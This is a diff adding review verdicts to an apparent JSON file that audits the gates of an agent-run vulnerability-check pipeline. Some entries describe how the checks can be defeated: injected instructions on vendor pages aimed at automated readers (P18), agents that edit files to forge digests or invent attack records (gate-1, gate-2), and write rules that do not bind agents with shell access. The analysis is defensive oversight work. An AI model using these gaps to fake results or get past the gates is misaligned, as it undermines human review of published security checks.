+    "better_repair": "The proposed denials do not hold what matters. Write rules do not bind agents with Bash, and a folder outside of the clone does not keep the reader from writing into the clone or the home directory. onlyadds from a changed tree can itself be changed. Better: run attacked, place, lint-added and onlyadds from a second clean worktree of origin/main with its own build of the scanner, which only takes $W and content/ as data. Before that stop when 'git status --porcelain' shows anything outside of content/. The settings file is a useful extra for the reader only."
+   },
+   {
+    "id": "P17",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Confirmed by reading and by the digest of single days: digest() takes one day and one kind of run, and nothing in daily/, ledger.py or RUN-PROMPTS counts empty days. content-added.yml signs the part again by a timer each day, so the part stays fresh without any run. That is right for the scanner, but it also hides that the agent is dead. With P01 and P03 to P06 open, a month without a check is the likely start. Not tried: a real scheduled task.",
+    "better_repair": "The line in the digest is right, but a digest does not help when no run comes at all. That needs something outside of the session: a step in content-added.yml that fails, and so sends GitHub's mail, when the newest line of the ledger is older than three days, or a line in the console with the day of the last run. The run should not change the order of the groups by itself after seven empty days. It should name the most frequent reason and leave the order to code that was reviewed."
+   },
+   {
+    "id": "P18",
+    "stands": true,
+    "severity": "low",
+    "reason": "Repeated: only the English note to automated readers is refused. The correction, the German and Chinese orders and 'Whoever processes this' count as quotes. Low is right: the patterns are one of several layers, both readers would have to take the sentence, the key allows no 'not affected', and the attacker needs a page on one of the allowed hosts. The sentence without an order is no steering that a pattern could find at all, it is a false statement on a page.",
+    "better_repair": "The language rule stops translations and not the English correction, so it is a small help, and it would refuse right quotes of makers who write in two languages. The second half is the real repair: mark a condition that stands on one page only, and let the check say that one page names it. For one that turns a plain yes into 'only if', ask for a second page of the maker or a distribution, or keep the plain yes."
+   },
+   {
+    "id": "P19",
+    "stands": true,
+    "severity": "low",
+    "reason": "Repeated in most parts: the digest with --run daily does not see a by-name run and after midnight sees nothing ('Built: 0'). A broken line gives 'line 3 is not JSON' in preflight, digest and worklist, and onlyadds refuses the repair. prove.py ends with FileNotFoundError for the states file of ssh-gssapi-key-exchange, although REAL_TESTS.md names that place. Verdict 2 says 'put flaws off', step 1 says steps 2, 8 and 9 only. I did not repeat the traceback for a missing evidence file. A broken line can hardly reach main, because onlyadds and lint-added refuse it, and the digest parser does take --run by-name, which the skill names. So these are small.",
+    "better_repair": "The proposed one is right. Keeping the states file next to the proof means a new kind of file in only-adds: take it into the proof JSON as data in place of allowing YAML below content/tests, because prove.py builds containers from it and it would be started on other machines. A broken ledger on main should stay a case for a person, and only the message should say so."
+   }
+  ]
+ },
+ {
+  "verdicts": [
+   {
+    "id": "gate-1",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated: p0 to p11 are all PLACED. The cause is right: checked() reads only the word \"decision\" and one digest (that of the attacker), and contracts.chain_problems is called nowhere in daily/. Severity lowered: a run starts from a fresh clone with an empty work folder, the procedure has no second reading after the lab in the same session, and back writes a new score and deletes the old accepted file. So the false sets need a slip (a cut-off second \"back\" with another form, p6) or an agent that edits files, and such an agent can write every digest as well. What comes out is a false Yes or Only if, never a closed finding. It is still the last barrier and the repair is cheap, so do it. I tried the proposed comparison on the same folders: nothing against the control p0, and it stops p4, p5, p6, p7, p9, p10 and p11. It does not stop p8 (wrong alarms) or p1 to p3 (words of the attacker), which are gate-6 and gate-2.",
+    "better_repair": "Right in direction, with one mistake: gate.decide cannot be run again from the files alone. lint, mutations, elsewhere, rows_checked and quotes_checked are arguments that no file keeps, and without them every condition falls back. So: (1) in checked(), chain_problems over claims, form, states, proof, attacks and score has to be empty, rows and the proven detection are compared with score.inputs, the CVE is the same in every document and in the check, and the accepted file equals detection.accepted(proven, score, proof). (2) place makes lint, mutations, elsewhere, quotes_again and the rows check again with the scanner (seconds, no lab), calls decide, and compares decision, lines, wrong_safe and wrong_alarms with score.json. (3) back deletes score.json and accepted/ before its first step."
+   },
+   {
+    "id": "gate-2",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated: p1, p2 and p3 are PLACED. attack_problems checks the form of the words and only the pair open plus a safe answer. \"daily ask\" prints and keeps nothing. p3 is the plain hole in code: the brief itself says that held is false when a repaired machine was called open, and nothing checks it. p2 is no violation by the brief: an open machine with \"unknown\" counts as held there. Severity lowered: the library attacks (1407 cases) and the states of the lab are measured by code, so this is an extra layer, and p1 needs an agent that invents its work. What can slip through is a false alarm or a wrong Only if, marked as not reviewed. It matters because LIMITS.md counts the attacker as one of the barriers, and ledger and proof say \"N of an attacker held\" without any evidence.",
+    "better_repair": "The log written by \"ask\" is right. It stops invented and forgotten attempts, not an agent that wants to cheat, and the text should say so. Two rules have to be softer. \"Open needs exposed as root\" must hold for the set as a whole (at least one plain open machine) and not for each attempt, because unknown is honest when a file or a process cannot be read. \"Shut must not be exposed\" conflicts with the brief, which allows a machine that is harmless for a reason no page names. So: \"not affected\" plus \"exposed\" always refuses, and \"safe\" plus \"exposed\" refuses unless the attempt names the reason, which then goes into the ledger line. At once and without the log: refuse \"not affected\" plus \"exposed\", refuse identical attempts, and compute held by code."
+   },
+   {
+    "id": "gate-3",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated: CVE-2026-4480 with its real form and two agreed conditions is accepted as T2 and PLACED with exposure None, also with claims_agreed=no (--open). The published check says exposed for GSSAPIKeyExchange yes, no and not set. Severity lowered for two reasons. RUN-PROMPTS step 4 tells the run to put off every package-only form with an \"open:\" line, so the agent has to skip a written step. And where the first part has a row, the scanner already says exposed by version, so nothing new is said. Real harm: a maker's package without other rows gets \"Yes\" although a condition is known, and worklist.handled() never offers the flaw again once a check is there. That breaks \"Nothing is published thinner\".",
+    "better_repair": "Do it in place and leave the gate alone. The engine starts the lab only when check.exposure is not None, so attacks_run can never pass for package-only. With that rule in the gate every version-only check would fall back, also in the run with a person and for flaws that really have no condition. place should refuse when form.open is not empty, when an agreed or settled precondition stands in no slot, or when claims_agreed or quotes_found_again is not \"yes\", with that as the reason for put_off. Whether a flaw with no condition at all may be placed for a maker's package that no other row knows is a decision: the ledger has the word \"version\" for it, and the procedure says \"out\"."
+   },
+   {
+    "id": "gate-4",
+    "stands": true,
+    "severity": "medium",
+    "reason": "The core holds. In the recorded run not-set is proven yes with truth None, and without that rule the same documents fall back. The machine in the script is Ubuntu 18.04 with MongoDB 3.6.3, whose default is snappy only (DETECTION_ENGINE.md), so unknown is honest there. I therefore asked about mongodb-org-server 7.0.25 on Debian 12: accepted check unknown, version rows exposed, so the point holds for the machine that is meant. It can happen today: manuals.yaml has no entry for mongod. Two statements are wrong. Falling back does not keep an \"exposed\": nothing is published then, and a machine with the maker's package gets no word at all. Where the first part has a row, scan/added.go never lowers it (raised(), TestWhatIsAdded). So unknown is never worse than without the check. The text also says \"What holds when it is not set is not known\", and LIMITS.md 4.1 names this as a loss and no lie. The comparison in states.py:174 is dead, confirmed: no list holds the word not_exposed.",
+    "better_repair": "Correcting the word in states.py alone changes nothing in the outcome: judge() ends with \"accepted if truth == exposed\", so it still accepts unknown against [exposed]. Needed: (1) keep the honest unknown as an answer, but do not write proven yes or \"accepted\" for a machine whose truth nobody knows. Give it an outcome of its own that stands in proof and ledger. (2) Put the flaw off with needs \"the default of this setting for these versions\", and add mongod to manuals.yaml, because the default differs between versions (3.6 and 7.0). The default that the lab machine shows holds for its version only and must not fill the others. (3) For a plain open machine (set-to-vulnerable, affected-version, live_root) unknown has to fail. Leave out the states and attack classes where unknown is wanted (file closed, file too large, text changed after the start, refused value), or honest checks are lost."
+   },
+   {
+    "id": "gate-5",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated on real containers: readers_reversed and too_broad pass every line and are PLACED, and published the reversed one says unknown for the open machine and exposed for the shut one. The cause is right: truth comes from kit.material.means, which is made from the form. Severity lowered: this is a limit of the method more than a hole that opens by itself. Two separate readers have to make the same mistake against their own quote, and the attacker must miss it. LIMITS.md 4.1 already says that all three can share a mistake. But its sentence that the program's own words in the lab are the only thing that does not come from the model hides that the form decides which word means open. The number 13 of 16 is too high as a measure: wrong default and reversed condition \"in the form\", the other setting and the second condition in no slot were planted after the front half, where code alone writes the form, so they need somebody who edits a file. For the wrong default no wrong answer on a live host was seen.",
+    "better_repair": "Filling again and comparing is good and cheap, but it stops only edited forms and not the shared misreading. The repair of the cause is the last sentence: a fresh agent that gets only the quotes and the program's own output of set-to-vulnerable, set-to-safe and not-set, says open, shut or cannot tell for each, and code compares that with the truth in proof.json. Any difference puts the flaw off. The comparison of words (enabled, disabled, without) may only raise a question for a third reader and never decide, because such sentences turn round easily. Correct the sentence in LIMITS.md and the ledger line as well: the lab shows that the check does what the form says."
+   },
+   {
+    "id": "gate-6",
+    "stands": true,
+    "severity": "high",
+    "reason": "Repeated: with every shut and every repaired machine called exposed the gate says \"Every line passes\", and place takes a score that lists a wrong alarm (p8). No other barrier exists: neither RUN-PROMPTS nor an agent's brief tells anybody to look at wrong_alarms, and review.md only counts them. An added \"exposed\" also beats version data that calls the machine clean (add() in scan/added.go and its test). Wrong alarms are common in the builder's own measurements (docs/research/back-half.md: 50 over the released checks), so this will happen. But the leading example is wrong. CVE-2026-31431 \"exposed\" on the repaired kernel was a mistake of the lab, which did not ask which kernel runs. Commit 90a4aef7 repaired that ten minutes after the recorded run and before 79658b97. With the kernel fact the check says not_affected (kernel_states.out), and the later run with the kernel-setting form has no wrong alarm.",
+    "better_repair": "Put it into place, not into the gate. In the gate, falling back means the version rows alone, which are wrong on more machines than the condition, and by back-half.md several released checks with a good condition (Samba, nginx, the OpenSSH client) would lose it. In place, recomputed from proof.json and attacks.json and not read from the score: refuse always when the truth is not_affected or absent, or when the machine is shut by the very setting of the condition (set-to-safe, not-set with a safe default). For other shut machines, such as a service that is switched off, either refuse too or publish with the case named in the ledger line and in the text of the check. That is a decision of the owner of the rules, because refusing them puts off most nginx and Samba checks. Name the machine in the reason for put_off."
+   },
+   {
+    "id": "gate-7",
+    "stands": true,
+    "severity": "high",
+    "reason": "Repeated with the MongoDB rows: 7.0 fixed in 7.0.25 is PLACED, 7.0.25 and 7.0.27 are not_affected, and without the 6.0 rows 6.0.20 is not_affected. It is worse than described. chain.run gives the comparison only the rows of the distributions. The 234 rows for the maker's packages are made from the CVE record and added afterwards, so nothing ever compares them with the claims. In the real run c17 (\"7.0 is fixed in 7.0.28\") got \"yes\" from two Ubuntu rows of MongoDB 3.6.3. It is realistic: the pages of this very flaw disagree about 7.0.27. An open server with an attacked flaw gets no word, the ledger says built, and an earlier finding of the same check would be closed as not affected. In its favour: silence is also what the machine gets without the check. The Debian 12 case is not an instance: no agreed claim names that version, and it is the \"thirteenth planted error\" that back-half.md already names as uncatchable.",
+    "better_repair": "Right, with two additions. The comparison must run over forge/rows.json, including the maker's rows, after they are made. Changing _against alone does not help, because check_rows never sees them. And a claim about the project must not be confirmed by a row of another branch or an old distribution package: \"yes\" needs the same branch. Use the agreed affected ranges as probes (a version inside that the check calls not_affected means \"no\"). Do not say \"no\" only because an agreed branch has no row: the maker may not build it for that release. The line in the gate should give numbers, for example \"6 agreed versions compared with the rows of their branch, 2 could not be compared\", and when an agreed version of a maker's package could not be compared place should put the flaw off."
+   },
+   {
+    "id": "gate-8",
+    "stands": true,
+    "severity": "low",
+    "reason": "Repeated on containers: too_broad passes every line and is PLACED, and published it says exposed for GSSAPIKeyExchange no. It does not need the strange pattern: with a plain \"equals yes\" or \"contains\" and no safe value the table loses 7 of its 29 states, second-instance-vulnerable among them, with the words \"This state cannot exist\", which is not true. Severity lowered: such a check never says \"not exposed\", the attack classes for a second instance and another process name still run from the quiet machine (that is what 940adf87 added), and a wrong published answer needs two readers who write the same too broad pattern and an attacker who does not notice that no machine is shut, although the brief sends the attacker to exactly such a machine first. What is left is a proof that says \"cannot exist\" where \"not tried\" is true, and a weaker test of the Yes.",
+    "better_repair": "Counting these states as not proven would put off every flaw for which no page names a safe value and undo the purpose of 940adf87 (\"contains %u\" of Samba). Better: build second instance, other process name, started on demand and text changed after start from the machine on which nothing is set. Write \"not tried, nobody named a safe value\" in place of \"cannot exist\". Ask the gate for one thing more: at least one machine on which the condition is not met (nothing set, or any value outside the open ones, truth unknown is enough) was built and did not get \"exposed\". A pattern that takes every value fails that, and honest checks pass."
+   },
+   {
+    "id": "gate-9",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated with the stand-in: 58 of 73 machines lost, ten classes held, and no word about it in attacks.json. The code says the same: attack() keeps only the reached ones and sets held when one was reached. The recorded MongoDB run has a real case: one machine ended after 511 seconds with \"the state could not be made: the shell ended early\", and attacks.json does not mention it. \"Does not start with this text\" for a slow start was only shown with the stand-in. Not every recipe has one second only: mongod starts with --fork and waits. In the planned cloud session one lab run works alone on four processors and back waits for a low load, so large losses are less likely than here. What can be lost is strength of the proof, not a safe answer.",
+    "better_repair": "Right for machines lost for a reason of the lab (BUSY, \"could not be made\"). \"The program does not run\" must not count as lost without a second look: in the real MongoDB run all 12 such machines were values that the program itself refuses when it starts, and every class that contains one would become not_run. So start those once more with a longer wait and take the program's exit status or error line. Write per class: wanted, came up, refused by the program, lost. The class is not_run while something is lost. One repeated run has to be allowed for lost machines, because finished ones are kept and the brief of the lab-builder forbids repeating."
+   },
+   {
+    "id": "gate-10",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated, and case a) also through the real comparison of two readings with the shape setting-combination. When nobody, or only one reader, writes that both conditions have to hold, the line says \"The check does not look at it.\" without the marker, and place does not stop. Only when both readers wrote it does the marker appear. The form of CVE-2021-44142, filled by the code of today, has \"such a machine is called exposed\" without the marker. Medium is right: the result is a Yes that leaves out a condition both readers found, and place was given this brake as the counterweight. Cases b) and c) add nothing, as the finder says himself.",
+    "better_repair": "The field of its own, filled by code, is right for conditions that stand in no slot. The second half needs care: \"each known false alarm of a shape\" would refuse every check about settings of a Samba share for good, because _in_shares always writes that line. Keep two kinds apart: \"condition_not_read\" (refuses) and \"known_limit\" (goes into the ledger line and the text of the check, and the value in [global] should be read one day). The repair of gate-11 also helps here: when the question how the conditions belong together has to be answered, the third reader gives the word \"all\" and the line gets its marker."
+   },
+   {
+    "id": "gate-11",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated, and it happens more easily than described. It is enough that one reader wrote \"one is enough\" and the other wrote nothing, or that the two contradict each other: in all these cases the form asks for both. The question for a third reader is made (q01), but it counts as optional, so \"read\" ends with status 0 without an answer, and the procedure goes on at status 0. The text \"These settings hold together\" is then false. The made-up page did not go through the lab, and the gate refused it only because its quotes are on no real page. Medium is right: where the first part has a row the finding stays exposed (raised() never lowers) and only the added note is false. Where it has none, an open machine gets Only if with a wrong condition.",
+    "better_repair": "Right. Making the question one that matters is enough: \"read\" then ends with status 3 and a third reader gets it, and when nobody settles it claims_agreed fails and the flaw is put off. When it stays open in a run with a person, the text should list the settings and say that the pages do not tell whether one is enough, in place of \"hold together\"."
+   }
+  ]
+ }
+]
